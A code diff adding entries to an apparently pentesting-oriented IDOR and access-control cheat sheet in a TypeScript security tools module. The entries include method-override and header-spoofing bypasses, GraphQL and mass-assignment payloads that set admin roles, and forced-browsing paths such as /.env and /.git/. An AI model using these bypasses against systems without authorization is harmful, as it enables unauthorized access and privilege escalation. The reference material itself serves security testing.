+                        'HPP: ?id=123&id[]=456&id=789',
                     ]
                 },
                 'http': {
@@ -1354,9 +2705,13 @@ export const securityTools: Tool[] = [
                         'GET /admin → PUT /admin',
                         'GET /admin → DELETE /admin',
                         'GET /admin → PATCH /admin',
+                        'GET /admin → HEAD /admin',
+                        'GET /admin → OPTIONS /admin',
                         'X-HTTP-Method-Override: PUT',
                         'X-Method-Override: DELETE',
                         '_method=PUT (form parameter)',
+                        '?_method=DELETE',
+                        'Content-Type: application/x-www-form-urlencoded → application/json',
                     ]
                 },
                 'path': {
@@ -1366,6 +2721,12 @@ export const securityTools: Tool[] = [
                         '/api/user/123%2f..%2f456',
                         '/api/user/123;id=456',
                         '/api/v1/user/123 → /api/v2/user/123',
+                        '/api/user/123 → /api/admin/user/123',
+                        '/api/user/123 → /api/user/123/admin',
+                        '/api/user/123 → /api/user/123?admin=true',
+                        '/api/user/123 → /api/user/123.json',
+                        '/api/user/123 → /api/user/123.xml',
+                        '/api/user/123 → /api/user/123%2ejson',
                     ]
                 },
                 'headers': {
@@ -1374,10 +2735,19 @@ export const securityTools: Tool[] = [
                         'X-Original-URL: /admin',
                         'X-Rewrite-URL: /admin',
                         'X-Forwarded-For: 127.0.0.1',
+                        'X-Forwarded-Host: 127.0.0.1',
+                        'X-Forwarded-Prefix: /admin',
                         'X-Remote-IP: 127.0.0.1',
+                        'X-Remote-Addr: 127.0.0.1',
                         'X-Client-IP: 127.0.0.1',
                         'X-Real-IP: 127.0.0.1',
+                        'X-Originating-IP: 127.0.0.1',
+                        'X-Host: 127.0.0.1',
                         'Referer: https://admin.target.com',
+                        'Origin: https://admin.target.com',
+                        'X-Requested-With: XMLHttpRequest',
+                        'X-User-Id: 1',
+                        'X-UserId: 1',
                     ]
                 },
                 'graphql': {
@@ -1387,6 +2757,56 @@ export const securityTools: Tool[] = [
                         'Introspection → find hidden queries',
                         'Batching: [{query1},{query2}]',
                         'Aliases: { a: user(id:1) b: user(id:2) }',
+                        'Fragments: reuse fields across IDs',
+                        'Mutation: mutation { updateUser(id:124, role:"admin"){...} }',
+                        'Node interface: query { node(id:"..."){...} }',
+                        'Check field-level authorization, not just query-level',
+                    ]
+                },
+                'mass': {
+                    title: 'Mass Assignment',
+                    items: [
+                        'Add: "role":"admin", "is_admin":true, "verified":true',
+                        'Add: "account_id":1, "user_id":1, "owner_id":1',
+                        'Add: "balance":999999, "credits":999999',
+                        'Add: "email_verified":true, "status":"active"',
+                        'Add: "permissions":["admin"], "groups":["admin"]',
+                        'Add: "created_at":"1970-01-01", "updated_at":"1970-01-01"',
+                        'Try nested objects: {"user":{"role":"admin"}}',
+                        'Try arrays: {"roles":["admin","user"]}',
+                        'Check PUT/PATCH vs POST — different binders',
+                        'Check framework-specific params: _method, __proto__, constructor',
+                        'Look for hidden fields in HTML forms and API docs',
+                    ]
+                },
+                'forced': {
+                    title: 'Forced Browsing / Discovery',
+                    items: [
+                        '/admin, /administrator, /admin.php, /admin/',
+                        '/api/admin, /api/v1/admin, /internal, /private',
+                        '/backup, /backups, /.git/, /.env, /.svn/',
+                        '/debug, /actuator, /actuator/env, /swagger-ui.html',
+                        '/console, /phpmyadmin, /server-status, /server-info',
+                        '/robots.txt, /sitemap.xml, /crossdomain.xml',
+                        '/.well-known/security.txt',
+                        'Try HTTP verbs and case variations: /Admin, /ADMIN',
+                        'Try path normalization: //admin, /./admin, /admin/.',
+                        'Try extension changes: /admin.json, /admin.xml, /admin.html',
+                    ]
+                },
+                'objects': {
+                    title: 'Object Types to Test',
+                    items: [
+                        'Users / accounts / profiles',
+                        'Orders / invoices / receipts / payments',
+                        'Documents / files / attachments / uploads',
+                        'Messages / comments / notifications',
+                        'Teams / organizations / workspaces',
+                        'API keys / tokens / sessions',
+                        'Support tickets / reports',
+                        'Addresses / payment methods',
+                        'Courses / lessons / enrollments',
+                        'Shopping carts / wishlists',
                     ]
                 },
                 'params': {
@@ -1395,6 +2815,26 @@ export const securityTools: Tool[] = [
                         'id, user_id, account_id, doc_id, order_id',
                         'file, filename, path, report, invoice',
                         'email, username, uid, guid, pid',
+                        'org_id, tenant_id, workspace_id, team_id',
+                        'project_id, task_id, ticket_id, case_id',
+                        'message_id, comment_id, post_id',
+                        'key, token, session, api_key',
+                        'ref, referrer, owner, parent_id',
+                    ]
+                },
+                'checklist': {
+                    title: 'Testing Checklist',
+                    items: [
+                        'Map every object reference (IDs, UUIDs, filenames) in requests.',
+                        'Create two accounts and swap identifiers between them.',
+                        'Test horizontal (same role) and vertical (lower→higher role) access.',
+                        'Check read, update, delete — not just read.',
+                        'Test both API and UI paths; UI may hide what the API allows.',
+                        'Try removed/disabled accounts and expired sessions.',
+                        'Check GraphQL, REST, and batch/bulk endpoints.',
+                        'Verify server-side authorization, not client-side hiding.',
+                        'Look for predictable IDs (sequential, timestamp-based).',
+                        'Test with different Content-Types and HTTP methods.',
                     ]
                 }
             };
@@ -1408,7 +2848,11 @@ export const securityTools: Tool[] = [
                 path: 'Path Traversal IDs',
                 headers: 'Header Bypasses',
                 graphql: 'GraphQL IDOR',
+                mass: 'Mass Assignment',
+                forced: 'Forced Browsing / Discovery',
+                objects: 'Object Types',
                 params: 'Vulnerable Parameters',
+                checklist: 'Testing Checklist',
             };
 
             const selected: CheatsheetSection[] = category === 'all'
